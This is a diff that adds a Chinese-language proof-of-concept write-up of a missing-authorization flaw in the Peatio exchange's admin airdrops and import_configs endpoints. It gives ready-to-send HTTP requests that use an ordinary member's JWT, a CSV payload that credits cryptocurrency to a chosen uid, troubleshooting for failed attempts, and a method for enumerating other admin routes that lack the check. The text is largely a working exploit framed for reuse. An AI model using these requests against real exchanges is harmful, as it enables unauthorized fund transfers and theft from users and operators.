@@ -1,0 +1,57 @@
+# Peatio admin /api/v2/peatio/admin/airdrops 与 /import_configs 缺 admin_authorize! —— member JWT 垂直越权（POC）
+
+## 前置条件
+1. 一个已注册并通过邮箱确认的普通 Barong 账号（role=member 即可，无需任何特权）；
+2. 用该账号 `POST /api/v2/barong/identity/sessions` 换取 aud=peatio 的 RS256 JWT；
+3. 空投 CSV 列名必须为 `uid,currency_id,amount`（列名敏感）。
+
+## 验证请求与判据
+### ① 空投入口（核心）
+```
+POST https://<HOST>/api/v2/peatio/admin/airdrops HTTP/1.1
+Authorization: Bearer <member JWT>
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="file"; filename="a.csv"
+Content-Type: text/csv
+
+uid,currency_id,amount
+IDD3D6D6FCA8,btc,0.0001
+------X--
+```
+判据：HTTP 201 `{"result":"Airdrop processing started"}`
+⚠ 201 只证明进入了管理员空投处理逻辑（鉴权缺失确认）；转账是否真正落账取决于后续处理流程，**资金到账尚未实测**，复用者先在自己的受控 uid 上小额验证。
+
+### ② 同族对照：配置导入
+```
+POST https://<HOST>/api/v2/peatio/admin/import_configs
+Authorization: Bearer <member JWT>
+multipart: file=a.json 内容 {}
+```
+判据：HTTP 201 `[]`
+
+### ③ 基线对照（证明 403 才是正常校验）
+同一 member JWT 下：
+- `GET /api/v2/peatio/admin/listing_wallet` → 403 `{"errors":["admin.ability.not_permitted"]}`
+- `POST /api/v2/peatio/admin/listing_wallet/withdrawals`、`/admin/bot_wallets/1/withdrawals`、`/admin/listing_wallet/funding_transfers` → 均 403
+- `POST /api/v2/peatio/admin/adjustments/new`（参数齐全 asset_account_code=103&receiving_account_code=202&currency_id=btc&amount=0.0001&category=asset_registration&receiving_member_uid=<uid>）→ 403（参数不全时先 422）
+→ 其它 admin 端点全部 403，唯独 airdrops/import_configs 返回 201，即逐路由缺校验，而非全局鉴权失效或校验时序假象。
+
+## 原理（源码依据）
+上游 openware/peatio master（raw.githubusercontent.com）：
+- `app/api/v2/admin/airdrops.rb`：`post '/airdrops' do Peatio::Airdrop.new.process(current_user, params) ... end` —— 路由体内**无 admin_authorize!**；
+- `lib/peatio/airdrop.rb`：按 CSV 列 currency_id/amount/uid 创建 Transfer，debit 调用者账户、credit 指定 uid；Operation 仅校验金额非负，**无余额充足校验**；
+- `import_configs` 同族路由同样未挂能力校验。
+
+## 利用面（未闭环，谨慎表述）
+若空投 Transfer 正常入账：任意普通账号即可把可提余额 credit 到任意指定 uid（借方为调用者自己，且无余额校验）——"入账侧无鉴权"+"无余额校验"构成资金面写原语。该资金流在本轮**未完成实测**，后续验证时先小金额、目标用自有受控 uid。
+
+## 失败常见原因
+- 401：JWT 缺失/过期，或 aud 不是 peatio（重新 POST /api/v2/barong/identity/sessions 签发）；
+- airdrops/import_configs 也返回 403 admin.ability.not_permitted：说明该部署已打补丁或自定义了路由（上游修复后本洞关闭）；
+- adjustments/new 返回 422：参数不全，补齐后再看是否 403（先 422 后 403 属正常时序，勿误判为校验生效）；
+- 空投 201 后无到账：201 ≠ 转账完成，Airdrop.process 为异步处理，需查 balances/transfers/操作记录确认；CSV 列名错误会导致处理失败但 201 照返。
+
+## 探测面扩展
+该缺失是逐路由模式：用同一 member JWT 遍历 `/api/v2/peatio/admin/*` 的 GET/POST，凡非 403 即候选缺校验路由（以 /admin/listing_wallet 的 403 为基线）。完整路由清单可先从 `/api/v2/peatio/management/swagger` 匿名拉取。
